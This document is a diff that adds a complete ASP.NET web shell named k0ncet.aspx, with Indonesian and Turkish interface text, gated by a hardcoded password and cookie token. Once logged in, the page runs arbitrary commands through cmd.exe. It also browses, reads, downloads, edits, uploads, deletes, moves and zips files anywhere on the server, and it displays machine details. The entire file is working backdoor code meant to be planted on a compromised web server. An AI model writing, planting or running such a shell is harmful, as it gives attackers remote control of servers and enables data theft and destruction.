@@ -1,0 +1,674 @@
+<%@ Page Language="C#" AutoEventWireup="true" %>
+<%@ Import Namespace="System" %>
+<%@ Import Namespace="System.IO" %>
+<%@ Import Namespace="System.Text" %>
+<%@ Import Namespace="System.Diagnostics" %>
+<%@ Import Namespace="System.IO.Compression" %>
+<%@ Import Namespace="System.Collections.Generic" %>
+<%@ Import Namespace="System.Linq" %>
+<%@ Import Namespace="System.Web" %>
+
+<script runat="server">
+    const string K0NCET_PASS = "k0ncet123";
+    const string K0NCET_COOKIE = "k0ncet_ok";
+    const string K0NCET_TOKEN = "4d648921b9f347ef00fd5f122f3da00cc36ea7edac884af1e9edc41cb21b0907";
+
+    bool k0ncet_https()
+    {
+        return Request.IsSecureConnection || Request.ServerVariables["SERVER_PORT"] == "443";
+    }
+
+    bool k0ncet_authed()
+    {
+        var c = Request.Cookies[K0NCET_COOKIE];
+        return c != null && c.Value == K0NCET_TOKEN;
+    }
+
+    void k0ncet_set_auth()
+    {
+        var c = new HttpCookie(K0NCET_COOKIE, K0NCET_TOKEN);
+        c.Expires = DateTime.Now.AddDays(7);
+        c.Path = "/";
+        c.Secure = k0ncet_https();
+        c.HttpOnly = true;
+        Response.Cookies.Add(c);
+    }
+
+    void k0ncet_clear_auth()
+    {
+        var c = new HttpCookie(K0NCET_COOKIE, "");
+        c.Expires = DateTime.Now.AddHours(-1);
+        c.Path = "/";
+        Response.Cookies.Add(c);
+    }
+
+    // ===== FUNGSI TAMBAHAN =====
+    bool copy_dir(string src, string dst)
+    {
+        try
+        {
+            if (!Directory.Exists(src)) return false;
+            if (!Directory.Exists(dst)) Directory.CreateDirectory(dst);
+            foreach (var file in Directory.GetFiles(src))
+            {
+                File.Copy(file, Path.Combine(dst, Path.GetFileName(file)), true);
+            }
+            foreach (var dir in Directory.GetDirectories(src))
+            {
+                copy_dir(dir, Path.Combine(dst, Path.GetFileName(dir)));
+            }
+            return true;
+        }
+        catch { return false; }
+    }
+
+    bool del_dir(string dir)
+    {
+        try
+        {
+            if (!Directory.Exists(dir)) return false;
+            Directory.Delete(dir, true);
+            return true;
+        }
+        catch { return false; }
+    }
+
+    bool zip_dir(string src, string zipFile)
+    {
+        try
+        {
+            if (File.Exists(zipFile)) File.Delete(zipFile);
+            ZipFile.CreateFromDirectory(src, zipFile);
+            return true;
+        }
+        catch { return false; }
+    }
+
+    string human_size(long bytes)
+    {
+        if (bytes >= 1073741824) return Math.Round(bytes / 1073741824.0, 2) + " GB";
+        if (bytes >= 1048576) return Math.Round(bytes / 1048576.0, 2) + " MB";
+        if (bytes >= 1024) return Math.Round(bytes / 1024.0, 2) + " KB";
+        return bytes + " B";
+    }
+
+    string sort_link(string col, string path, string sort, string dir)
+    {
+        string newdir = (sort == col && dir == "asc") ? "desc" : "asc";
+        return "?path=" + HttpUtility.UrlEncode(path) + "&sort=" + col + "&dir=" + newdir;
+    }
+
+    string perms(string file)
+    {
+        string info = "";
+        try
+        {
+            var attr = File.GetAttributes(file);
+            if ((attr & FileAttributes.Directory) == FileAttributes.Directory) info = "d";
+            else info = "-";
+
+            // .NET tidak expose Unix perms langsung; gunakan atribut dasar
+            bool ro = (attr & FileAttributes.ReadOnly) == FileAttributes.ReadOnly;
+            info += "r";
+            info += ro ? "-" : "w";
+            info += "x";
+            info += "r";
+            info += ro ? "-" : "w";
+            info += "x";
+            info += "r";
+            info += ro ? "-" : "w";
+            info += "x";
+        }
+        catch { info = "??????????"; }
+        return info;
+    }
+
+    bool is_writable(string p)
+    {
+        try
+        {
+            var attr = File.GetAttributes(p);
+            return (attr & FileAttributes.ReadOnly) != FileAttributes.ReadOnly;
+        }
+        catch { return false; }
+    }
+
+    bool is_readable(string p)
+    {
+        try { File.GetAttributes(p); return true; }
+        catch { return false; }
+    }
+
+    string run_cmd(string cmd)
+    {
+        try
+        {
+            var psi = new ProcessStartInfo();
+            psi.FileName = "cmd.exe";
+            psi.Arguments = "/c " + cmd + " 2>&1";
+            psi.RedirectStandardOutput = true;
+            psi.RedirectStandardError = true;
+            psi.UseShellExecute = false;
+            psi.CreateNoWindow = true;
+            var p = Process.Start(psi);
+            string output = p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd();
+            p.WaitForExit();
+            return output;
+        }
+        catch (Exception ex) { return ex.Message; }
+    }
+
+    int cmp_items(string a, string b, string path, string sort, string dir)
+    {
+        string fa = Path.Combine(path, a);
+        string fb = Path.Combine(path, b);
+        int r = 0;
+        if (sort == "size")
+        {
+            long va = Directory.Exists(fa) ? -1 : new FileInfo(fa).Length;
+            long vb = Directory.Exists(fb) ? -1 : new FileInfo(fb).Length;
+            r = va.CompareTo(vb);
+        }
+        else if (sort == "date")
+        {
+            DateTime va = Directory.Exists(fa) ? Directory.GetLastWriteTime(fa) : File.GetLastWriteTime(fa);
+            DateTime vb = Directory.Exists(fb) ? Directory.GetLastWriteTime(fb) : File.GetLastWriteTime(fb);
+            r = va.CompareTo(vb);
+        }
+        else
+        {
+            r = string.Compare(a.ToLower(), b.ToLower());
+        }
+        return dir == "desc" ? -r : r;
+    }
+
+    string path = "";
+    string sort = "name";
+    string dir = "asc";
+    string search = "";
+    string bulk_msg = "";
+
+    protected void Page_Load(object sender, EventArgs e)
+    {
+        // Logout
+        if (Request.QueryString["logout"] != null)
+        {
+            k0ncet_clear_auth();
+            string self = Request.Url.AbsolutePath;
+            Response.Redirect(self);
+            return;
+        }
+
+        bool authed = k0ncet_authed();
+        bool login_err = false;
+
+        if (!authed && Request.HttpMethod == "POST" && Request.Form["pass"] != null)
+        {
+            if (Request.Form["pass"].Trim() == K0NCET_PASS)
+            {
+                k0ncet_set_auth();
+                authed = true;
+            }
+            else login_err = true;
+        }
+
+        if (!authed)
+        {
+            RenderLogin(login_err);
+            Response.End();
+            return;
+        }
+
+        // Path
+        path = Request.QueryString["path"];
+        if (string.IsNullOrEmpty(path)) path = Server.MapPath("~");
+        path = path.Replace("\\", "/").TrimEnd('/');
+        if (path == "") path = "/";
+
+        sort = Request.QueryString["sort"] ?? "name";
+        dir = (Request.QueryString["dir"] == "desc") ? "desc" : "asc";
+        search = (Request.QueryString["search"] ?? "").Trim();
+
+        // Bulk action
+        if (Request.Form["bulk_action"] != null && Request.Form["bulk_action"] != "" && Request.Form.GetValues("selected") != null)
+        {
+            string action = Request.Form["bulk_action"];
+            var selected = Request.Form.GetValues("selected");
+            int ok = 0, fail = 0;
+            foreach (var sel in selected)
+            {
+                string s = sel.Replace("\\", "/");
+                if (action == "delete")
+                {
+                    if (Directory.Exists(s)) { if (del_dir(s)) ok++; else fail++; }
+                    else { try { File.Delete(s); ok++; } catch { fail++; } }
+                }
+                else if (action == "chmod" && Request.Form["bulk_perm"] != null)
+                {
+                    try
+                    {
+                        var attr = File.GetAttributes(s);
+                        // set readonly jika perm mengandung '4' atau '444'
+                        if (Request.Form["bulk_perm"].Contains("4")) File.SetAttributes(s, attr | FileAttributes.ReadOnly);
+                        else File.SetAttributes(s, attr & ~FileAttributes.ReadOnly);
+                        ok++;
+                    }
+                    catch { fail++; }
+                }
+                else if (action == "copy" && Request.Form["bulk_dest"] != null)
+                {
+                    string dest = Request.Form["bulk_dest"].TrimEnd('/') + "/" + Path.GetFileName(s);
+                    if (Directory.Exists(s)) { if (copy_dir(s, dest)) ok++; else fail++; }
+                    else { try { File.Copy(s, dest, true); ok++; } catch { fail++; } }
+                }
+                else if (action == "move" && Request.Form["bulk_dest"] != null)
+                {
+                    string dest = Request.Form["bulk_dest"].TrimEnd('/') + "/" + Path.GetFileName(s);
+                    try
+                    {
+                        if (Directory.Exists(s)) Directory.Move(s, dest);
+                        else File.Move(s, dest);
+                        ok++;
+                    }
+                    catch { fail++; }
+                }
+                else if (action == "zip")
+                {
+                    string zipName = path + "/" + Path.GetFileName(s) + ".zip";
+                    if (Directory.Exists(s)) { if (zip_dir(s, zipName)) ok++; else fail++; }
+                    else
+                    {
+                        try
+                        {
+                            if (File.Exists(zipName)) File.Delete(zipName);
+                            using (var z = ZipFile.Open(zipName, ZipArchiveMode.Create))
+                            {
+                                z.CreateEntryFromFile(s, Path.GetFileName(s));
+                            }
+                            ok++;
+                        }
+                        catch { fail++; }
+                    }
+                }
+            }
+            bulk_msg = "<font color=\"green\">Bulk " + HttpUtility.HtmlEncode(action) + ": " + ok + " berhasil, " + fail + " gagal.</font>";
+        }
+
+        // Upload multiple
+        if (Request.Files.Count > 0 && Request.Files[0] != null)
+        {
+            int ok = 0, fail = 0;
+            for (int i = 0; i < Request.Files.Count; i++)
+            {
+                var f = Request.Files[i];
+                if (f != null && f.ContentLength > 0)
+                {
+                    try { f.SaveAs(Path.Combine(path, f.FileName)); ok++; }
+                    catch { fail++; }
+                }
+            }
+            if (ok + fail > 0)
+                bulk_msg += "<tr><td style=\"padding:8px\"><font color=\"green\">Upload: " + ok + " berhasil, " + fail + " gagal.</font></td></tr>";
+        }
+
+        // Make dir
+        if (Request.Form["mkdir"] != null && Request.Form["mkdir"] != "")
+        {
+            string newdir = path + "/" + Request.Form["mkdir"].Trim();
+            if (!Directory.Exists(newdir))
+            {
+                try { Directory.CreateDirectory(newdir); bulk_msg += "<font color=\"green\">Make Dir Berhasil: " + HttpUtility.HtmlEncode(Request.Form["mkdir"]) + "</font><br />"; }
+                catch { bulk_msg += "<font color=\"red\">Make Dir Gagal..</font><br />"; }
+            }
+            else bulk_msg += "<font color=\"red\">Directory sudah ada..</font><br />";
+        }
+
+        // Shell command
+        string shellOut = "";
+        if (Request.Form["cmd"] != null && Request.Form["cmd"] != "")
+        {
+            shellOut = "<b>Command:</b> " + HttpUtility.HtmlEncode(Request.Form["cmd"]) + "<br /><pre>" + HttpUtility.HtmlEncode(run_cmd(Request.Form["cmd"])) + "</pre>";
+        }
+
+        // File view
+        if (Request.QueryString["filesrc"] != null)
+        {
+            string fs = Request.QueryString["filesrc"];
+            string content = File.Exists(fs) ? File.ReadAllText(fs) : "File tidak ditemukan";
+            Response.Write("<!DOCTYPE HTML><HTML><HEAD><title>k0ncet.aspx</title><style>body{font-family:monospace;font-weight:bold;font-size:18px;background:#c5c5c5;color:#000}pre{white-space:pre-wrap;word-wrap:break-word}</style></HEAD><BODY>");
+            Response.Write("<br /><center><b>Current File : </b>" + HttpUtility.HtmlEncode(fs) + "</center><br />");
+            Response.Write("<div style=\"max-width:920px;margin:0 auto\"><pre>" + HttpUtility.HtmlEncode(content) + "</pre></div>");
+            Response.Write("<center><a href=\"?path=" + HttpUtility.UrlEncode(path) + "\">[ Kembali ]</a></center>");
+            Response.Write("<hr width=\"920\" color=\"black\"/><center><a href=\"?logout=1\">Logout</a></center></BODY></HTML>");
+            Response.End();
+            return;
+        }
+
+        // Download
+        if (Request.QueryString["download"] != null)
+        {
+            string file = Request.QueryString["download"];
+            if (File.Exists(file))
+            {
+                Response.Clear();
+                Response.ContentType = "application/octet-stream";
+                Response.AddHeader("Content-Disposition", "attachment; filename=\"" + Path.GetFileName(file) + "\"");
+                Response.AddHeader("Content-Length", new FileInfo(file).Length.ToString());
+                Response.WriteFile(file);
+                Response.End();
+                return;
+            }
+        }
+
+        // Option handler single
+        if (Request.QueryString["option"] != null && Request.Form["opt"] != null && Request.Form["opt"] != "" && Request.Form["opt"] != "delete" && Request.Form["opt"] != "bulk")
+        {
+            RenderOption();
+            Response.End();
+            return;
+        }
+
+        // Delete single
+        if (Request.QueryString["option"] != null && Request.Form["opt"] == "delete")
+        {
+            string p = Request.Form["path"];
+            string type = Request.Form["type"];
+            if (type == "dir")
+            {
+                if (del_dir(p)) Response.Write("<center><font color=\"green\">Delete Directory Berhasil..</font></center><br />");
+                else Response.Write("<center><font color=\"red\">Delete Directory Gagal..</font></center><br />");
+            }
+            else
+            {
+                try { File.Delete(p); Response.Write("<center><font color=\"green\">Delete File Berhasil..</font></center><br />"); }
+                catch { Response.Write("<center><font color=\"red\">Delete File Gagal..</font></center><br />"); }
+            }
+        }
+
+        // Render main page
+        RenderMain(shellOut);
+    }
+
+    void RenderLogin(bool login_err)
+    {
+        Response.Write("<!DOCTYPE HTML><HTML><HEAD><title>k0ncet.aspx</title><style>");
+        Response.Write("body{font-family:monospace;font-weight:bold;font-size:18px;background:#c5c5c5;color:#000;margin:0;padding:40px}");
+        Response.Write(".box{max-width:420px;margin:80px auto;padding:24px;border:3px solid #000;background:#ddd}");
+        Response.Write("input{font-size:18px;font-weight:bold;padding:8px;border:1px solid #000;border-radius:5px;width:100%;box-sizing:border-box;margin:8px 0}");
+        Response.Write("button{font-size:18px;font-weight:bold;padding:8px 16px;border:1px solid #000;border-radius:5px;cursor:pointer}");
+        Response.Write(".err{color:red;margin-bottom:8px}");
+        Response.Write("</style></HEAD><BODY><div class=\"box\"><h2>k0ncet.aspx login</h2>");
+        if (login_err) Response.Write("<p class=\"err\">Sifre yanlis.</p>");
+        Response.Write("<form method=\"POST\" action=\"\"><label>Password</label>");
+        Response.Write("<input type=\"password\" name=\"pass\" autofocus required>");
+        Response.Write("<button type=\"submit\">Login</button></form></div></BODY></HTML>");
+    }
+
+    void RenderOption()
+    {
+        string opt = Request.Form["opt"];
+        string p = Request.Form["path"];
+        string name = Request.Form["name"];
+        Response.Write("<!DOCTYPE HTML><HTML><HEAD><title>k0ncet.aspx</title><style>body{font-family:monospace;font-weight:bold;font-size:18px;background:#c5c5c5;color:#000}</style></HEAD><BODY>");
+        Response.Write("<br /><center>" + HttpUtility.HtmlEncode(p) + "<br /><br />");
+
+        if (opt == "chmod")
+        {
+            if (Request.Form["perm"] != null)
+            {
+                try
+                {
+                    var attr = File.GetAttributes(p);
+                    if (Request.Form["perm"].Contains("4")) File.SetAttributes(p, attr | FileAttributes.ReadOnly);
+                    else File.SetAttributes(p, attr & ~FileAttributes.ReadOnly);
+                    Response.Write("<font color=\"green\">Chmod Success..</font><br />");
+                }
+                catch { Response.Write("<font color=\"red\">Chmod Gagal..</font><br />"); }
+            }
+            Response.Write("<form method=\"POST\">Permission : <input name=\"perm\" type=\"text\" size=\"4\" value=\"0644\" />");
+            Response.Write("<input type=\"hidden\" name=\"path\" value=\"" + HttpUtility.HtmlEncode(p) + "\">");
+            Response.Write("<input type=\"hidden\" name=\"opt\" value=\"chmod\"><input type=\"submit\" value=\"Save\" /></form>");
+        }
+        else if (opt == "rename")
+        {
+            if (Request.Form["newname"] != null)
+            {
+                try
+                {
+                    string dest = path + "/" + Request.Form["newname"];
+                    if (Directory.Exists(p)) Directory.Move(p, dest);
+                    else File.Move(p, dest);
+                    Response.Write("<font color=\"green\">Rename Berhasil..</font><br />");
+                    name = Request.Form["newname"];
+                }
+                catch { Response.Write("<font color=\"red\">Rename Gagal..</font><br />"); }
+            }
+            Response.Write("<form method=\"POST\">New Name : <input name=\"newname\" type=\"text\" size=\"20\" value=\"" + HttpUtility.HtmlEncode(name) + "\" />");
+            Response.Write("<input type=\"hidden\" name=\"path\" value=\"" + HttpUtility.HtmlEncode(p) + "\">");
+            Response.Write("<input type=\"hidden\" name=\"opt\" value=\"rename\"><input type=\"submit\" value=\"Save\" /></form>");
+        }
+        else if (opt == "edit")
+        {
+            if (Request.Form["src"] != null)
+            {
+                try { File.WriteAllText(p, Request.Form["src"]); Response.Write("<font color=\"green\">Edit File Berhasil..</font><br />"); }
+                catch { Response.Write("<font color=\"red\">Edit File Gagal..</font><br />"); }
+            }
+            string content = File.Exists(p) ? File.ReadAllText(p) : "";
+            Response.Write("<form method=\"POST\"><textarea cols=130 rows=10 name=\"src\">" + HttpUtility.HtmlEncode(content) + "</textarea><br />");
+            Response.Write("<input type=\"hidden\" name=\"path\" value=\"" + HttpUtility.HtmlEncode(p) + "\">");
+            Response.Write("<input type=\"hidden\" name=\"opt\" value=\"edit\"><input type=\"submit\" value=\"Save\" /></form>");
+        }
+        else if (opt == "copy")
+        {
+            if (Request.Form["dest"] != null)
+            {
+                string dest = Request.Form["dest"];
+                if (Directory.Exists(p)) { if (copy_dir(p, dest)) Response.Write("<font color=\"green\">Copy Dir Berhasil..</font><br />"); else Response.Write("<font color=\"red\">Copy Dir Gagal..</font><br />"); }
+                else { try { File.Copy(p, dest, true); Response.Write("<font color=\"green\">Copy File Berhasil..</font><br />"); } catch { Response.Write("<font color=\"red\">Copy File Gagal..</font><br />"); } }
+            }
+            Response.Write("<form method=\"POST\">Destination Path : <input name=\"dest\" type=\"text\" size=\"40\" value=\"" + HttpUtility.HtmlEncode(p) + "\" />");
+            Response.Write("<input type=\"hidden\" name=\"path\" value=\"" + HttpUtility.HtmlEncode(p) + "\">");
+            Response.Write("<input type=\"hidden\" name=\"opt\" value=\"copy\"><input type=\"submit\" value=\"Copy\" /></form>");
+        }
+        else if (opt == "move")
+        {
+            if (Request.Form["dest"] != null)
+            {
+                string dest = Request.Form["dest"];
+                try
+                {
+                    if (Directory.Exists(p)) Directory.Move(p, dest);
+                    else File.Move(p, dest);
+                    Response.Write("<font color=\"green\">Move Berhasil..</font><br />");
+                }
+                catch { Response.Write("<font color=\"red\">Move Gagal..</font><br />"); }
+            }
+            Response.Write("<form method=\"POST\">Destination Path : <input name=\"dest\" type=\"text\" size=\"40\" value=\"" + HttpUtility.HtmlEncode(p) + "\" />");
+            Response.Write("<input type=\"hidden\" name=\"path\" value=\"" + HttpUtility.HtmlEncode(p) + "\">");
+            Response.Write("<input type=\"hidden\" name=\"opt\" value=\"move\"><input type=\"submit\" value=\"Move\" /></form>");
+        }
+        else if (opt == "zip")
+        {
+            string zipName = path + "/" + Path.GetFileName(p) + ".zip";
+            if (Directory.Exists(p)) { if (zip_dir(p, zipName)) Response.Write("<font color=\"green\">Zip Dir Berhasil..</font><br />"); else Response.Write("<font color=\"red\">Zip Dir Gagal..</font><br />"); }
+            else
+            {
+                try
+                {
+                    if (File.Exists(zipName)) File.Delete(zipName);
+                    using (var z = ZipFile.Open(zipName, ZipArchiveMode.Create))
+                    {
+                        z.CreateEntryFromFile(p, Path.GetFileName(p));
+                    }
+                    Response.Write("<font color=\"green\">Zip File Berhasil..</font><br />");
+                }
+                catch { Response.Write("<font color=\"red\">Zip File Gagal..</font><br />"); }
+            }
+        }
+        else if (opt == "extract")
+        {
+            try
+            {
+                ZipFile.ExtractToDirectory(p, path, true);
+                Response.Write("<font color=\"green\">Extract Berhasil..</font><br />");
+            }
+            catch { Response.Write("<font color=\"red\">Extract Gagal..</font><br />"); }
+        }
+
+        Response.Write("<br /><a href=\"?path=" + HttpUtility.UrlEncode(path) + "\">[ Kembali ]</a></center>");
+        Response.Write("<hr width=\"920\" color=\"black\"/><center><a href=\"?logout=1\">Logout</a></center></BODY></HTML>");
+    }
+
+    void RenderMain(string shellOut)
+    {
+        // Scan
+        var dirs = new List<string>();
+        var files = new List<string>();
+        try
+        {
+            foreach (var d in Directory.GetDirectories(path))
+            {
+                string nm = Path.GetFileName(d);
+                if (search == "" || nm.IndexOf(search, StringComparison.OrdinalIgnoreCase) >= 0) dirs.Add(nm);
+            }
+            foreach (var f in Directory.GetFiles(path))
+            {
+                string nm = Path.GetFileName(f);
+                if (search == "" || nm.IndexOf(search, StringComparison.OrdinalIgnoreCase) >= 0) files.Add(nm);
+            }
+        }
+        catch { }
+
+        dirs.Sort((a, b) => cmp_items(a, b, path, sort, dir));
+        files.Sort((a, b) => cmp_items(a, b, path, sort, dir));
+
+        Response.Write("<!DOCTYPE HTML><HTML><HEAD><title>k0ncet.aspx</title><style>");
+        Response.Write("body{font-family:monospace;font-weight:bold;font-size:18px;background:#c5c5c5;color:#000}");
+        Response.Write("#content tr:hover{background:#ccc}#content .first{background:#ccc}");
+        Response.Write("table{border:3px #000 solid}a{color:#000;text-decoration:none}a:hover{color:#00f}");
+        Response.Write("input,select,textarea{border:1px #000 solid;border-radius:5px}");
+        Response.Write("input{font-size:18px;font-weight:bold;padding:5px}select{font-size:19px}textarea{font-size:10px}");
+        Response.Write("td,tr{padding:2px 5px}");
+        Response.Write(".toolbar{max-width:920px;margin:10px auto;padding:10px;border:2px solid #000;background:#ddd}");
+        Response.Write(".info-box{max-width:920px;margin:10px auto;padding:10px;border:2px solid #000;background:#eee;font-size:15px}");
+        Response.Write("</style></HEAD><BODY>");
+        Response.Write("<hr width=\"920\" color=\"black\"/><hr width=\"920\" color=\"black\"/>");
+        Response.Write("<center><p><h2>Your IP : " + HttpUtility.HtmlEncode(Request.UserHostAddress) + "</h2></p></center>");
+        Response.Write("<hr width=\"920\" color=\"black\"/>");
+        Response.Write("<div class=\"info-box\"><b>Server Info:</b> .NET " + Environment.Version + " | OS: " + Environment.OSVersion + " | Machine: " + Environment.MachineName + "</div>");
+
+        // Breadcrumb
+        Response.Write("<table width=\"920\" border=\"1px\" cellpadding=\"7\" cellspacing=\"0\" align=\"center\">");
+        Response.Write("<tr><td style=\"padding:8px\">Current Path : ");
+        string[] parts = path.Split('/');
+        for (int i = 0; i < parts.Length; i++)
+        {
+            if (parts[i] == "" && i == 0) { Response.Write("<a href=\"?path=/\">/</a>"); continue; }
+            if (parts[i] == "") continue;
+            string acc = "";
+            for (int j = 0; j <= i; j++) { acc += parts[j]; if (j != i) acc += "/"; }
+            Response.Write("<a href=\"?path=" + HttpUtility.UrlEncode(acc) + "\">" + HttpUtility.HtmlEncode(parts[i]) + "</a>/");
+        }
+        Response.Write("</td></tr>");
+
+        // Upload form
+        Response.Write("<tr><td style=\"padding:8px\"><form enctype=\"multipart/form-data\" method=\"POST\">");
+        Response.Write("Upload File(s) : <input type=\"file\" name=\"file[]\" multiple /><input type=\"submit\" value=\"Upload\" /></form></td></tr>");
+
+        // Make Dir
+        Response.Write("<tr><td style=\"padding:8px\"><form method=\"POST\" style=\"display:inline\">");
+        Response.Write("Make Dir : <input type=\"text\" name=\"mkdir\" placeholder=\"folder_baru\" required /><input type=\"submit\" value=\"Buat\" /></form></td></tr>");
+
+        // Shell
+        Response.Write("<tr><td style=\"padding:8px\"><form method=\"POST\" style=\"display:inline\">");
+        Response.Write("Shell : <input type=\"text\" name=\"cmd\" placeholder=\"dir\" size=\"40\" /><input type=\"submit\" value=\"Exec\" /></form></td></tr>");
+        if (shellOut != "") Response.Write("<tr><td style=\"padding:8px\">" + shellOut + "</td></tr>");
+
+        // Search
+        Response.Write("<tr><td style=\"padding:8px\"><form method=\"GET\" style=\"display:inline\">");
+        Response.Write("<input type=\"hidden\" name=\"path\" value=\"" + HttpUtility.HtmlEncode(path) + "\">");
+        Response.Write("Search : <input type=\"text\" name=\"search\" value=\"" + HttpUtility.HtmlEncode(search) + "\" placeholder=\"nama file/folder\" /><input type=\"submit\" value=\"Cari\" /></form></td></tr>");
+
+        if (bulk_msg != "") Response.Write("<tr><td style=\"padding:8px\">" + bulk_msg + "</td></tr>");
+        Response.Write("</table>");
+
+        // Bulk toolbar
+        Response.Write("<div class=\"toolbar\"><form method=\"POST\" id=\"bulkForm\">");
+        Response.Write("<input type=\"hidden\" name=\"bulk_action\" id=\"bulk_action\" value=\"\" />");
+        Response.Write("<select id=\"bulkSelect\" onchange=\"setBulk()\">");
+        Response.Write("<option value=\"\">-- Bulk Action --</option>");
+        Response.Write("<option value=\"delete\">Delete Selected</option>");
+        Response.Write("<option value=\"chmod\">Chmod Selected</option>");
+        Response.Write("<option value=\"copy\">Copy Selected</option>");
+        Response.Write("<option value=\"move\">Move Selected</option>");
+        Response.Write("<option value=\"zip\">Zip Selected</option></select>");
+        Response.Write("<input type=\"text\" id=\"bulkExtra\" placeholder=\"perm / dest path\" style=\"display:none\" />");
+        Response.Write("<button type=\"button\" onclick=\"submitBulk()\">Apply</button></form>");
+        Response.Write("<script>");
+        Response.Write("function setBulk(){var v=document.getElementById('bulkSelect').value;var e=document.getElementById('bulkExtra');");
+        Response.Write("if(v=='chmod'){e.style.display='inline';e.placeholder='mis. 0644';e.name='bulk_perm';}");
+        Response.Write("else if(v=='copy'||v=='move'){e.style.display='inline';e.placeholder='dest path';e.name='bulk_dest';}");
+        Response.Write("else{e.style.display='none';e.name='';}}");
+        Response.Write("function submitBulk(){var v=document.getElementById('bulkSelect').value;if(v==''){alert('Pilih aksi bulk');return;}");
+        Response.Write("var checked=document.querySelectorAll('input[name=\\'selected[]\\']:checked');if(checked.length==0){alert('Pilih minimal 1 item');return;}");
+        Response.Write("document.getElementById('bulk_action').value=v;document.getElementById('bulkForm').submit();}");
+        Response.Write("function toggleAll(cb){var cbs=document.querySelectorAll('input[name=\\'selected[]\\']');for(var i=0;i<cbs.length;i++)cbs[i].checked=cb.checked;}");
+        Response.Write("</script></div>");
+
+        // Table
+        Response.Write("<div id=\"content\"><table width=\"920\" border=\"1.5px\" cellpadding=\"5\" cellspacing=\"0\" align=\"center\">");
+        Response.Write("<tr class=\"first\"><td><center><input type=\"checkbox\" onclick=\"toggleAll(this)\" /></center></td>");
+        Response.Write("<td><center><a href=\"" + sort_link("name", path, sort, dir) + "\">Name</a></center></td>");
+        Response.Write("<td><center><a href=\"" + sort_link("size", path, sort, dir) + "\">Size</a></center></td>");
+        Response.Write("<td><center><a href=\"" + sort_link("date", path, sort, dir) + "\">Date Modified</a></center></td>");
+        Response.Write("<td><center><a href=\"" + sort_link("perm", path, sort, dir) + "\">Permissions</a></center></td>");
+        Response.Write("<td><center>Options</center></td></tr>");
+
+        // Dirs
+        foreach (var d in dirs)
+        {
+            string full = path + "/" + d;
+            string dateStr = Directory.GetLastWriteTime(full).ToString("dd-MM-yyyy HH:mm");
+            Response.Write("<tr>");
+            Response.Write("<td><center><input type=\"checkbox\" name=\"selected[]\" value=\"" + HttpUtility.HtmlEncode(full) + "\" form=\"bulkForm\" /></center></td>");
+            Response.Write("<td><a href=\"?path=" + HttpUtility.HtmlEncode(full) + "\">" + HttpUtility.HtmlEncode(d) + "/</a></td>");
+            Response.Write("<td><center>--</center></td>");
+            Response.Write("<td><center>" + dateStr + "</center></td>");
+            Response.Write("<td><center>" + perms(full) + "</center></td>");
+            Response.Write("<td><center><form method=\"POST\" action=\"?option&path=" + HttpUtility.UrlEncode(path) + "\">");
+            Response.Write("<select name=\"opt\"><option value=\"\"></option><option value=\"delete\">Delete</option><option value=\"chmod\">Chmod</option><option value=\"rename\">Rename</option><option value=\"copy\">Copy</option><option value=\"move\">Move</option><option value=\"zip\">Zip</option></select>");
+            Response.Write("<input type=\"hidden\" name=\"type\" value=\"dir\"><input type=\"hidden\" name=\"name\" value=\"" + HttpUtility.HtmlEncode(d) + "\">");
+            Response.Write("<input type=\"hidden\" name=\"path\" value=\"" + HttpUtility.HtmlEncode(full) + "\"><input type=\"submit\" value=\"Oke\" /></form></center></td></tr>");
+        }
+
+        Response.Write("<tr class=\"first\"><td></td><td></td><td></td><td></td><td></td><td></td></tr>");
+
+        // Files
+        foreach (var f in files)
+        {
+            string full = path + "/" + f;
+            string size = human_size(new FileInfo(full).Length);
+            string dateStr = File.GetLastWriteTime(full).ToString("dd-MM-yyyy HH:mm");
+            bool isZip = Path.GetExtension(f).ToLower() == ".zip";
+            Response.Write("<tr>");
+            Response.Write("<td><center><input type=\"checkbox\" name=\"selected[]\" value=\"" + HttpUtility.HtmlEncode(full) + "\" form=\"bulkForm\" /></center></td>");
+            Response.Write("<td><a href=\"?filesrc=" + HttpUtility.UrlEncode(full) + "&path=" + HttpUtility.UrlEncode(path) + "\">" + HttpUtility.HtmlEncode(f) + "</a>");
+            Response.Write("&nbsp;<a href=\"?download=" + HttpUtility.UrlEncode(full) + "\" title=\"Download\">[DL]</a></td>");
+            Response.Write("<td><center>" + size + "</center></td>");
+            Response.Write("<td><center>" + dateStr + "</center></td>");
+            Response.Write("<td><center>" + perms(full) + "</center></td>");
+            Response.Write("<td><center><form method=\"POST\" action=\"?option&path=" + HttpUtility.UrlEncode(path) + "\">");
+            Response.Write("<select name=\"opt\"><option value=\"\"></option><option value=\"delete\">Delete</option><option value=\"chmod\">Chmod</option><option value=\"rename\">Rename</option><option value=\"edit\">Edit</option><option value=\"copy\">Copy</option><option value=\"move\">Move</option><option value=\"zip\">Zip</option>");
+            if (isZip) Response.Write("<option value=\"extract\">Extract</option>");
+            Response.Write("</select><input type=\"hidden\" name=\"type\" value=\"file\"><input type=\"hidden\" name=\"name\" value=\"" + HttpUtility.HtmlEncode(f) + "\">");
+            Response.Write("<input type=\"hidden\" name=\"path\" value=\"" + HttpUtility.HtmlEncode(full) + "\"><input type=\"submit\" value=\"Oke\" /></form></center></td></tr>");
+        }
+
+        Response.Write("</table></div>");
+        Response.Write("<center><a href=\"?logout=1\">Logout</a><hr width=\"920\" color=\"black\"/><center></BODY></HTML>");
+    }
+</script>
+<%
+    // Entry point: Page_Load sudah menangani semuanya
+%>
